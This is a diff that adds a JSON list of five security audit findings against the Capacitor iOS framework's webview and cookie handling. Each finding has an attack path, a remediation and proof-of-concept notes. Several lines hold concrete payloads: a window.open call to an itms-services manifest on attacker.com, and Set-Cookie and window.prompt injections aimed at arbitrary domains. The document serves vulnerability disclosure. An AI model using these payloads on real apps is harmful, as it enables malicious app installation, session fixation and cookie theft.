@@ -1,0 +1,75 @@
+[
+  {
+    "severity": "HIGH",
+    "location": "ios/Capacitor/Capacitor/WebViewDelegationHandler.swift:308-312",
+    "title": "Arbitrary URL Scheme Launch via createWebViewWith Without Validation",
+    "description": "The WKUIDelegate method `createWebViewWith` passes any URL from a `window.open()` call directly to `UIApplication.shared.open()` without any URL scheme validation, domain allowlist check, or user confirmation. This bypasses the navigation policy enforcement in `decidePolicyFor` because WebKit calls `createWebViewWith` directly for programmatic `window.open()` calls without first consulting the navigation delegate.",
+    "impact": "Malicious JavaScript running in the webview (via XSS on any content loaded in the app, or from content on an allowedNavigation domain) can invoke arbitrary iOS URL schemes. This enables: initiating phone calls (tel:), sending SMS messages (sms:), triggering enterprise app installation (itms-services://), launching arbitrary third-party apps via custom URL schemes, and potentially running iOS Shortcuts (shortcuts://). Some of these actions proceed without additional user confirmation on certain iOS versions.",
+    "attack_path": "1. Attacker achieves XSS in content loaded by the Capacitor app (or content on an allowedNavigation host). 2. JavaScript executes `window.open('itms-services://?action=download-manifest&url=https://attacker.com/evil.plist')`. 3. WebKit calls `createWebViewWith` on the delegation handler. 4. The handler calls `UIApplication.shared.open(url)` with the attacker-controlled URL. 5. iOS processes the itms-services URL scheme, potentially triggering enterprise app installation with attacker-controlled manifest.",
+    "evidence": [
+      "ios/Capacitor/Capacitor/WebViewDelegationHandler.swift:308-312"
+    ],
+    "remediation": "Implement URL scheme validation in `createWebViewWith` before passing to UIApplication.shared.open. Maintain an allowlist of permitted URL schemes (e.g., https, http, mailto) and either block or prompt the user for confirmation when opening non-allowlisted schemes. Consider mirroring the navigation policy checks from `decidePolicyFor`.",
+    "poc_video_notes": "From a page loaded in the Capacitor webview, inject JavaScript: `window.open('tel:+15551234567')` or `window.open('itms-services://?action=download-manifest&url=https://attacker.com/manifest.plist')`. Observe that the phone dialer opens or enterprise install is triggered without any Capacitor-level validation."
+  },
+  {
+    "severity": "HIGH",
+    "location": "ios/Capacitor/Capacitor/Plugins/HttpRequestHandler.swift:114-129",
+    "title": "Cross-Domain Cookie Injection via HTTP Response Set-Cookie Header Parsing",
+    "description": "The `setCookiesFromResponse` method extracts the domain from the Set-Cookie header value itself and uses that domain as both the cookie's domain AND the URL parameter for the HTTPCookieStorage API. This means a malicious server can set cookies for arbitrary domains in the app's shared cookie storage. The `CapacitorCookieManager.setCookie(domain, action)` method constructs a URL from the attacker-controlled domain, then uses that same URL for `HTTPCookie.cookies(withResponseHeaderFields:for:)` and `jar.setCookies(_:for:mainDocumentURL:)`, causing the domain validation to trivially pass since the cookie domain matches the constructed URL.",
+    "impact": "Any server the app communicates with via the CapacitorHttp plugin can inject cookies for arbitrary third-party domains into the app's shared HTTPCookieStorage. This enables: session fixation attacks against third-party services, CSRF token manipulation, tracking cookie injection, and cross-service authentication confusion. Since URLSession.shared attaches cookies from HTTPCookieStorage to outgoing requests, subsequent native HTTP requests to victim domains will include the attacker-injected cookies.",
+    "attack_path": "1. JavaScript in the webview calls `CapacitorHttp.request({url: 'https://attacker.com/inject'})`. 2. Attacker's server responds with `Set-Cookie: session=attacker_session; domain=.victim-bank.com; path=/`. 3. `setCookiesFromResponse` extracts domain='.victim-bank.com' from the header. 4. Calls `CapacitorCookieManager.setCookie('.victim-bank.com', 'session=attacker_session; domain=.victim-bank.com; path=/')`. 5. `getServerUrl('.victim-bank.com')` constructs `URL('http://.victim-bank.com')`. 6. `HTTPCookie.cookies(withResponseHeaderFields:for:)` creates the cookie since domain matches URL. 7. Cookie is stored in HTTPCookieStorage.shared for `.victim-bank.com`. 8. Subsequent `CapacitorHttp.request({url: 'https://victim-bank.com/transfer'})` includes the injected session cookie.",
+    "evidence": [
+      "ios/Capacitor/Capacitor/Plugins/HttpRequestHandler.swift:114-129",
+      "ios/Capacitor/Capacitor/Plugins/CapacitorCookieManager.swift:57-63",
+      "ios/Capacitor/Capacitor/Plugins/CapacitorCookieManager.swift:27-29",
+      "ios/Capacitor/Capacitor/Plugins/CapacitorCookieManager.swift:40"
+    ],
+    "remediation": "In `setCookiesFromResponse`, use the actual response URL (from `response.url`) as the `for:` parameter in `HTTPCookie.cookies(withResponseHeaderFields:for:)` and `jar.setCookies(_:for:mainDocumentURL:)`. This ensures the standard cookie domain-scoping rules are enforced by the system, preventing a server from setting cookies for domains it doesn't own. Example: `let cookies = HTTPCookie.cookies(withResponseHeaderFields: headers, for: response.url!); jar.setCookies(cookies, for: response.url!, mainDocumentURL: nil)`.",
+    "poc_video_notes": "Set up an attacker server that returns `Set-Cookie: evil=injected; domain=.target.com; path=/`. From the Capacitor app, use the CapacitorHttp plugin to make a request to the attacker server. Then make a request to target.com and observe the injected cookie in the request headers using a proxy like mitmproxy."
+  },
+  {
+    "severity": "MEDIUM-HIGH",
+    "location": "ios/Capacitor/Capacitor/WebViewDelegationHandler.swift:245-277",
+    "title": "Prompt-Based Cookie/Config API Ignores Frame Origin Allowing Cross-Origin Access",
+    "description": "The `runJavaScriptTextInputPanelWithPrompt` WKUIDelegate method implements a synchronous bridge for cookie and HTTP configuration operations. It processes JSON payloads from `window.prompt()` calls to handle CapacitorCookies.get, CapacitorCookies.set, CapacitorCookies.isEnabled, and CapacitorHttp operations. The `initiatedByFrame` (WKFrameInfo) parameter containing the caller's security origin is completely ignored. This is a SEPARATE code path from the WKScriptMessageHandler bridge access (already reported), using the JavaScript prompt mechanism instead of webkit.messageHandlers.",
+    "impact": "A cross-origin iframe loaded within the Capacitor webview (e.g., from an allowedNavigation domain, or via a legitimate third-party embed) can call `window.prompt()` with a Capacitor-formatted JSON payload to: (1) read all non-httpOnly cookies for the app's server URL, (2) set cookies for any arbitrary domain in the app's shared cookie storage, (3) determine whether CapacitorCookies and CapacitorHttp plugins are enabled (information disclosure for further attacks).",
+    "attack_path": "1. A Capacitor app loads a page containing a cross-origin iframe (e.g., `<iframe src='https://ads.thirdparty.com/widget'>`). 2. The third-party content (or an attacker who compromised it) executes: `var cookies = window.prompt(JSON.stringify({type: 'CapacitorCookies.get'}))`. 3. The `runJavaScriptTextInputPanelWithPrompt` handler parses the JSON and returns all non-httpOnly cookies for the app's server URL. 4. Alternatively: `window.prompt(JSON.stringify({type: 'CapacitorCookies.set', action: 'auth=stolen; domain=.evil.com', domain: '.evil.com'}))` sets cookies for arbitrary domains.",
+    "evidence": [
+      "ios/Capacitor/Capacitor/WebViewDelegationHandler.swift:245-277",
+      "ios/Capacitor/Capacitor/WebViewDelegationHandler.swift:253-254",
+      "ios/Capacitor/Capacitor/WebViewDelegationHandler.swift:257-264"
+    ],
+    "remediation": "Check the `frame.securityOrigin` parameter before processing Capacitor-specific prompt payloads. Only allow the prompt-based API when the calling frame's origin matches the app's configured server URL or local URL. For cross-origin frames, fall through to the standard prompt UI handler. Example: `guard frame.securityOrigin.host == bridge?.config.serverURL.host else { /* fall through to regular prompt */ }`.",
+    "poc_video_notes": "Create a Capacitor app page that embeds a cross-origin iframe. In the iframe's JavaScript, call `var result = window.prompt(JSON.stringify({type:'CapacitorCookies.get'}))`. Observe that the iframe receives the app's cookies without being on the same origin. This is distinct from the WKScriptMessageHandler vector (finding #2) as it uses a completely different API (window.prompt vs webkit.messageHandlers.bridge.postMessage)."
+  },
+  {
+    "severity": "MEDIUM",
+    "location": "ios/Capacitor/Capacitor/Plugins/CapacitorCookies.swift:11-13 + CapacitorCookieManager.swift:74-86",
+    "title": "CapacitorCookies Plugin Enables Cross-Origin Cookie Reads for Arbitrary Domains",
+    "description": "The `getCookies` plugin method accepts an arbitrary URL parameter and returns all non-httpOnly cookies stored for that domain in the shared HTTPCookieStorage. The `getServerUrl(_ urlString:)` method in CapacitorCookieManager accepts any HTTP/HTTPS URL or bare hostname (prepending http://). This breaks the browser same-origin model where JavaScript can only access cookies for the current document's origin via document.cookie.",
+    "impact": "Any JavaScript running in the Capacitor webview can read cookies for any domain stored in the app's HTTPCookieStorage. Combined with the native HTTP plugin (which stores response cookies in the shared storage), this creates a cross-domain cookie exfiltration channel: make a native HTTP request to a target, the target's response cookies are stored, then read those cookies via the getCookies API regardless of origin restrictions. This can expose authentication tokens, session IDs, and other sensitive cookie values from third-party services the app interacts with.",
+    "attack_path": "1. JavaScript calls `CapacitorHttp.get({url: 'https://api.service.com/auth/callback'})` - the response sets cookies for api.service.com. 2. These cookies are stored in HTTPCookieStorage.shared by setCookiesFromResponse. 3. JavaScript then calls `Capacitor.Plugins.CapacitorCookies.getCookies({url: 'https://api.service.com'})`. 4. The plugin returns all non-httpOnly cookies for api.service.com, bypassing same-origin restrictions. 5. Attacker exfiltrates session tokens or API keys stored as non-httpOnly cookies.",
+    "evidence": [
+      "ios/Capacitor/Capacitor/Plugins/CapacitorCookies.swift:11-13",
+      "ios/Capacitor/Capacitor/Plugins/CapacitorCookieManager.swift:31-47",
+      "ios/Capacitor/Capacitor/Plugins/CapacitorCookieManager.swift:74-86",
+      "ios/Capacitor/Capacitor/Plugins/HttpRequestHandler.swift:214"
+    ],
+    "remediation": "Restrict the `getCookies` plugin method to only return cookies for the app's configured server URL or local URL. If cross-origin cookie access is needed as a feature, require explicit developer opt-in via the plugin configuration (e.g., a whitelist of domains) rather than allowing unrestricted access to the entire cookie jar.",
+    "poc_video_notes": "In a Capacitor app with CapacitorCookies enabled, use the developer console to call: `await Capacitor.Plugins.CapacitorCookies.getCookies({url: 'https://any-domain.com'})`. If any cookies exist for that domain (e.g., from a prior native HTTP request), they will be returned regardless of the current page's origin."
+  },
+  {
+    "severity": "MEDIUM",
+    "location": "ios/Capacitor/Capacitor/CAPBridgeViewController.swift:297",
+    "title": "Global HTTPCookieStorage Accept Policy Set to .always Disables Cookie Security Controls",
+    "description": "During webview preparation, the bridge unconditionally sets `HTTPCookieStorage.shared.cookieAcceptPolicy = HTTPCookie.AcceptPolicy.always`. This global setting forces the app to accept ALL cookies from ANY source without restriction, overriding any system-level cookie preferences. This applies to the entire app lifecycle and affects all HTTP communications made through URLSession (including those made by the native HTTP plugin, third-party SDKs, and any other networking code).",
+    "impact": "This setting amplifies the impact of other cookie-related vulnerabilities: (1) it ensures that cross-domain cookie injection (finding #2) always succeeds, (2) third-party tracking cookies are unconditionally accepted and persisted, (3) cookies set for overly broad domains (e.g., .com) will be accepted, and (4) any SDK or library in the app making HTTP requests will have their cookie policies overridden. Combined with the CapacitorCookies plugin's cross-origin read capability, this creates a complete cookie surveillance channel.",
+    "attack_path": "1. Capacitor sets cookieAcceptPolicy to .always at app launch. 2. Native HTTP requests to any server store all received cookies (including third-party, tracking, and overly-scoped cookies). 3. A malicious server can set cookies with broad domain scoping (.com, .co.uk, etc.) that would normally be rejected. 4. These cookies are then attached to subsequent requests and readable via the CapacitorCookies plugin. 5. An XSS or malicious iframe can use the getCookies API to enumerate and exfiltrate cookies set by any domain the app has communicated with.",
+    "evidence": [
+      "ios/Capacitor/Capacitor/CAPBridgeViewController.swift:297"
+    ],
+    "remediation": "Remove the blanket `.always` cookie accept policy or change it to `.onlyFromMainDocumentDomain`. If the app requires accepting cookies from specific servers for the native HTTP plugin to function correctly, implement selective cookie acceptance on a per-request basis rather than changing the global policy. Consider using a per-session URLSessionConfiguration with appropriate cookie policies for the native HTTP plugin instead of modifying the shared storage policy.",
+    "poc_video_notes": "Use a proxy to observe that the Capacitor app accepts and stores cookies from any server it connects to, including cookies with domain attributes that don't match the originating server (e.g., a response from evil.com setting a cookie for .example.com is stored). Verify by checking HTTPCookieStorage.shared.cookies in the debugger after making various HTTP requests."
+  }
+]
